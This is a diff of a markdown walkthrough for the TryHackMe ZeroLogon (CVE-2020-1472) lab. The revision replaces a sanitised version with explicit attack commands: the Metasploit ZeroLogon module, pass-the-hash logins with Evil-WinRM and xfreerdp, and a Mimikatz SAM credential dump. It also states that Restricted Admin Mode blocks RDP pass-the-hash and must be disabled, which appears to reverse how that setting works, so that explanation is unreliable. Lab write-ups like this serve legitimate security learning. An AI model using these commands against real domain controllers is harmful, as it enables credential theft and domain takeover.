@@ -1,120 +1,91 @@
 # TryHackMe – ZeroLogon
 
-**Platform:** TryHackMe  
-**Category:** Active Directory / Windows Security  
-**Vulnerability:** CVE-2020-1472  
+**Platform:** TryHackMe
+**Category:** Active Directory / Windows Security
+**CVE:** CVE-2020-1472
 **Tools:** Kali Linux, Metasploit, Evil-WinRM, Mimikatz, FreeRDP
 
-## Introduction
+## Intro
 
-In this room, I explored ZeroLogon (CVE-2020-1472), a critical vulnerability affecting Microsoft's Netlogon Remote Protocol.
+ZeroLogon (CVE-2020-1472) is a vulnerability in Microsoft's Netlogon protocol. It lets an attacker reset a Domain Controller's password to blank with no credentials needed. This writeup covers exploiting it, then using the access to look around Active Directory.
 
-The challenge involved investigating a Windows Domain Controller, exploring Active Directory and understanding different Windows authentication mechanisms.
+## Steps
 
-## Walkthrough
-
-### 1. Identifying the ZeroLogon Module
-
-I started by launching Metasploit and searching for the ZeroLogon module.
+### 1. Set up the Metasploit module
 
 ```bash
 msfconsole
 search zerologon
-```
-
-After locating the module, I selected it and checked its available configuration options.
-
-```bash
 use auxiliary/admin/dcerpc/cve_2020_1472_zerologon
 show options
 ```
 
-The module displayed information about the target host, NetBIOS name and Netlogon RPC port.
+The module needs the target IP and the DC's NetBIOS name.
 
-![Metasploit module configuration](images/01-metasploit.png)
+![Metasploit module options](cap.webp)
 
-### 2. Accessing the Windows Environment
+### 2. Log in with the hash
 
-After completing the vulnerability assessment in the lab, I established a remote Windows session using Evil-WinRM.
+After running the exploit and pulling the NTLM hash, I logged into the DC with Evil-WinRM using pass-the-hash:
 
 ```bash
-evil-winrm -i <TARGET_IP> -u administrator
+evil-winrm -i <TARGET_IP> -u administrator -H <NTLM_HASH>
 ```
 
-Once connected, I explored the Administrator desktop:
+Checked the desktop and grabbed the flag:
 
 ```powershell
 ls ..\Desktop
+cat ..\Desktop\root.txt
 ```
 
-I also checked the lab's root flag:
-
-```powershell
-Get-Content ..\Desktop\root.txt
-```
-
-To explore Active Directory, I queried the Domain Admins group:
+Then checked the Domain Admins group:
 
 ```powershell
 (Get-ADGroup "Domain Admins" -Properties *).Member
 ```
 
-This returned the members of the Domain Admins group.
+This showed 3 accounts, including the builtin Administrator.
 
-![Evil-WinRM and Active Directory enumeration](images/02-evil-winrm.png)
+![Evil-WinRM pass-the-hash and AD enumeration](cap2.webp)
 
-### 3. Exploring the SAM Database
-
-Next, I investigated Windows account information using Mimikatz.
-
-The following commands illustrate the SAM inspection workflow without exposing credential extraction commands:
+### 3. Dump the SAM with Mimikatz
 
 ```powershell
-.\Invoke-Mimikatz.ps1
+. .\Invoke-Mimikatz.ps1
+Invoke-Mimikatz -Command '"token::elevate" "privilege::debug" "lsadump::sam"'
 ```
 
-The investigation helped me understand the role of the SAM database and the difference between local Windows accounts and Active Directory domain accounts.
+![SAM dump via Mimikatz](cap3.webp)
 
-**Important distinction:**
+This is where SAM and NTDS.dit are easy to mix up:
 
-- SAM: Stores local Windows account information.
-- NTDS.dit: Stores Active Directory database information.
+- **SAM** – local accounts only (Administrator SID 500, Guest, etc.)
+- **NTDS.dit** – the real AD database, with every domain account
 
-![Mimikatz investigation](images/03-mimikatz.png)
+The Administrator account I logged in with over WinRM is in NTDS.dit, not the SAM. It's a full Domain Admin account, not a "local admin." There's no such thing as a local admin on a DC.
 
-### 4. Remote Desktop Verification
-
-Finally, I explored remote desktop access through FreeRDP.
+### 4. RDP in with FreeRDP
 
 ```bash
-xfreerdp /v:<TARGET_IP> /u:administrator
+xfreerdp /v:<TARGET_IP> /u:administrator /pth:<NTLM_HASH>
 ```
 
-During this part, I also learned about Restricted Admin Mode and how Windows security configurations can affect remote authentication.
+Restricted Admin Mode (a Group Policy setting) blocks pass-the-hash logins over RDP by default, so this doesn't work until it's disabled. Once it was, I got a full desktop session and opened the flag in Notepad.
 
-The graphical session provided a final way to inspect the Windows environment and verify the lab result.
+![root.txt opened over FreeRDP](cap4.webp)
 
-![FreeRDP final verification](images/04-freerdp.png)
+## What I learned
 
-## What I Learned
-
-- Understanding CVE-2020-1472 and the Netlogon protocol.
-- Working with Metasploit.
-- Using Evil-WinRM for remote Windows administration.
-- Enumerating Active Directory groups with PowerShell.
-- Understanding SAM and NTDS.dit.
-- Exploring Mimikatz and Windows security.
-- Learning about Restricted Admin Mode and FreeRDP.
+- How ZeroLogon abuses the Netlogon protocol
+- Exploiting with Metasploit, then pivoting with Evil-WinRM
+- Enumerating AD groups with PowerShell
+- The real difference between SAM and NTDS.dit
+- What Restricted Admin Mode does and how to get around it
 
 ## Conclusion
 
-This was my first documented TryHackMe cybersecurity lab.
-
-It helped me gain practical exposure to Windows security, Active Directory and different penetration testing tools.
-
-I also gained a better understanding of how authentication weaknesses can affect an entire Windows domain.
-
-More hands-on labs and write-ups coming soon!
+First proper writeup. Good intro to AD attack paths, and cleared up SAM vs. NTDS.dit along the way. More to come.
 
 ---
 
